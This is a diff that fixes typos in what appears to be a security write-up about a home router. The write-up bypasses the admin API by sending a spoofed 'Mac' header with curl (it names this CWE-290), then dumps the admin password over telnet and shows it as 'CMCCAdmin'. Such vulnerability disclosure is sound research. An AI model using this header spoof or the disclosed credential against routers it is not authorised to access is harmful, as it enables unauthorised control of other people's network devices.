@@ -28,7 +28,7 @@ curl -X POST --data '{}' http://192.168.1.1:8080/cgi-bin/info
 # {"reason":"mac_not_match","code":"8999999","data":{}}
 ```
 
-But what if you pretend you are the router?
+But what if you pretend to be the router?
 
 ```sh
 curl -X POST -H "Mac: <DEVICE_MAC>" --data '{}' http://192.168.1.1:8080/cgi-bin/info
@@ -39,7 +39,7 @@ The gate opens and the admin API is reachable. Classic CWE-290 — authenticatin
 
 ## 3. The real admin password
 
-With telnet access, youcan dump admin password from the `DevAuthInfo` field. Mine is:
+With telnet access, you can dump admin password from the `DevAuthInfo` field. Mine is:
 
 ```text
 CMCCAdmin
